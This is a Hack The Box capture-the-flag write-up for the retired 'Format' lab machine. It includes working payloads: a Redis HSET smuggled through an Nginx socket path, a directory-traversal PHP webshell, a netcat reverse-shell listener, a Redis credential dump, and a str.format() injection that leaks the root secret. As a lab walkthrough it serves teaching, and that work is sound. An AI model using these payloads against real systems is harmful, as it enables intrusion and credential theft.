@@ -1,0 +1,274 @@
+---
+title: "Format"
+description: "HackTheBox Format: Gitea source review reveals a directory traversal, an Nginx to Redis socket misconfiguration upgrades the account to pro, a PHP webshell gives www-data, and a str.format() injection in sudo license leaks the root secret."
+date: "2026-12-21"
+difficulty: "Easy"
+published: true
+---
+
+# Format
+
+[Machine link](https://app.hackthebox.com/machines/Format)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Format |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Linux (Debian) |
+| **Release** | 2023-05-12, retired 2023-09-30 |
+| **Target** | 10.129.229.3 |
+| **Attack vector** | Gitea source review, Nginx to Redis Unix socket request, PHP directory traversal RCE, Redis credential dump, Python `str.format()` injection |
+
+## Summary
+
+Format is a Linux machine that highlights security issues caused by how an application is wired together. The foothold involves reviewing PHP source code on Gitea, uncovering a local file read/write vulnerability through directory traversal, and abusing an Nginx reverse-proxy misconfiguration to send commands directly to a Redis Unix socket and upgrade an account to `pro`. That unlocks file uploads and RCE as `www-data`. Lateral movement queries the Redis database to recover cooper's SSH password, and privilege escalation exploits a Python `str.format()` injection in `/usr/bin/license`, runnable with sudo, to leak the root secret.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -A 10.129.229.3
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+80/tcp   open  http    nginx 1.18.0
+3000/tcp open  http    nginx 1.18.0
+|_http-title: Did not follow redirect to http://microblog.htb:3000/
+```
+
+Entering the IP redirects to `app.microblog.htb`, so add both hostnames to `/etc/hosts`:
+
+```bash
+echo "10.129.229.3 app.microblog.htb" | sudo tee -a /etc/hosts
+echo "10.129.229.3 microblog.htb" | sudo tee -a /etc/hosts
+```
+
+### Task 1
+
+**How many open TCP ports are listening on Format?**
+
+**Answer:** `3`
+
+### Task 2
+
+**The website on port 80 is a micro-blogging website. Users are allowed to create subdomains of what domain?**
+
+**Answer:** `microblog.htb`
+
+### Task 3
+
+**What application is hosted on TCP 3000?**
+
+![The Gitea repository for microblog](/images/writeups/hackthebox/format-gitea-repo.png)
+
+**Answer:** `gitea`
+
+### Task 4
+
+**What is the name of the file that each microblog gets that contains a list of all of the files holding the content of the microblog?**
+
+![The order.txt file in the Gitea repository](/images/writeups/hackthebox/format-order-txt.png)
+
+**Answer:** `order.txt`
+
+### Task 5
+
+**What is the relative path of the page in a microblog that contains a directory traversal?**
+
+Replacing the `id` value in the `POST /edit/index.php` request with `/etc/passwd` prints the contents of passwd:
+
+![Burp showing /etc/passwd returned through the id parameter](/images/writeups/hackthebox/format-passwd-lfi.png)
+
+**Answer:** `/edit/index.php`
+
+### Task 6
+
+**What kind of database is queried by the site to see if the user is pro or not?**
+
+Studying `microblog/microblog-template/index.php` on Gitea reveals the database type.
+
+**Answer:** `redis`
+
+### Task 7
+
+**Once your account is pro, what is the third option available alongside h1 and txt?**
+
+Create a post, intercept the request in Burp Suite, and send it to Repeater. To make the account pro, exploit the Nginx to Redis proxy by sending a crafted request to the Redis Unix socket:
+
+```http
+HSET /static/unix:%2Fvar%2Frun%2Fredis%2Fredis%2Esock:admin%20pro%20%22true%22%20aa/styles.css HTTP/1.1
+Host: microblog.htb
+```
+
+The normal edit page shows only `h1` and `txt`:
+
+![The edit page before the account is pro](/images/writeups/hackthebox/format-edit-blog.png)
+
+After the Redis command, `img` appears as a third option:
+
+![The edit page with the pro img option](/images/writeups/hackthebox/format-pro-edit.png)
+
+**Answer:** `img`
+
+### Task 8
+
+**What is the relative path to the writable folder only available to pro users?**
+
+Uploading an image produces a URL containing `uploads`.
+
+**Answer:** `/uploads`
+
+### Task 9
+
+**What user is the webserver running as?**
+
+Exploit the directory traversal to write a PHP file into the uploads directory:
+
+```text
+id=../uploads/admin.php&txt=<?php echo "admin"; ?>
+```
+
+![Burp request writing a PHP file through the traversal](/images/writeups/hackthebox/format-webshell.png)
+
+Then write a webshell:
+
+```text
+id=../uploads/admin.php&txt=<?php system($_REQUEST['cmd']); ?>
+```
+
+![Burp request writing the PHP webshell](/images/writeups/hackthebox/format-webshell-payload.png)
+
+Visiting `?cmd=id` shows `uid=33(www-data)`. Set up a listener and request a reverse shell:
+
+```bash
+nc -lvnp 4444
+```
+
+```text
+connect to [10.10.14.177] from (UNKNOWN) [10.129.229.3] 53138
+www-data@format:~/microblog/admin/uploads$
+```
+
+`www-data` can list `/home/cooper` but cannot read `user.txt`.
+
+**Answer:** `www-data`
+
+### Task 10
+
+**What is the cooper user's password?**
+
+Query the Redis database through its Unix socket:
+
+```bash
+redis-cli -s /var/run/redis/redis.sock
+```
+
+```text
+keys *
+HGETALL cooper.dooper
+username
+cooper.dooper
+password
+zoop…cooper
+```
+
+**Answer:** `zoop…cooper`
+
+### Task 11: User Flag
+
+SSH in as cooper and read the flag:
+
+```bash
+ssh cooper@10.129.229.3
+```
+
+```console
+cooper@format:~$ ls
+user.txt
+cooper@format:~$ cat user.txt
+84eb…25b2
+```
+
+### Task 12
+
+**What is the full path to the binary that cooper can run with root privileges using sudo?**
+
+```bash
+sudo -l
+```
+
+```text
+User cooper may run the following commands on format:
+    (root) /usr/bin/license
+```
+
+**Answer:** `/usr/bin/license`
+
+### Task 13
+
+**What is the hidden secret used by the application?**
+
+Reading `/usr/bin/license` shows a plaintext license key built with `str.format()`:
+
+```python
+license_key = (prefix + username + "{license.license}" + firstlast).format(license=l)
+```
+
+The hidden secret is read from `/root/license/secret`, then used to derive an encryption key. Insert a crafted Redis user whose fields resolve the format string to the secret:
+
+```console
+$ redis-cli -s /var/run/redis/redis.sock
+redis /var/run/redis/redis.sock> hset rooted username rooted
+redis /var/run/redis/redis.sock> hset rooted first-name "password:"
+redis /var/run/redis/redis.sock> hset rooted last-name "{license.__init__.__globals__[secret]}"
+```
+
+Run the license tool with sudo. The plaintext output leaks the secret:
+
+```console
+$ sudo /usr/bin/license -p rooted
+
+Plaintext license key:
+microblogrooted?1h<pFY!#.bE2mFruVt.uuGh6s\_1:ej2d(YNpG9password:unCR…w0rd
+```
+
+**Answer:** `unCR…w0rd`
+
+---
+
+## Root Flag
+
+The leaked secret is also root's password. Switch user and read the flag:
+
+```console
+cooper@format:~$ su -
+Password:
+root@format:~# cat root.txt
+582b…d8f2
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Format](/images/writeups/hackthebox/format-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Public repositories expose design decisions.** Gitea's `order.txt` and template source revealed both the file layout and the Redis-backed pro check.
+- **A proxy misconfiguration can reach internal sockets.** Passing a Redis command through the Nginx to Unix socket path changed the account to pro without any Redis credentials.
+- **A writable upload path plus traversal is code execution.** Writing a PHP file outside the intended content directory turned a blog editor into a webshell.
+- **Redis often holds more than cache data.** Dumping the hashes exposed the SSH password that the web application never needed to print.
+- **`str.format()` on attacker-controlled strings is a sandbox escape.** Nested attribute access reached `__globals__` and returned the secret used to derive the license encryption key.
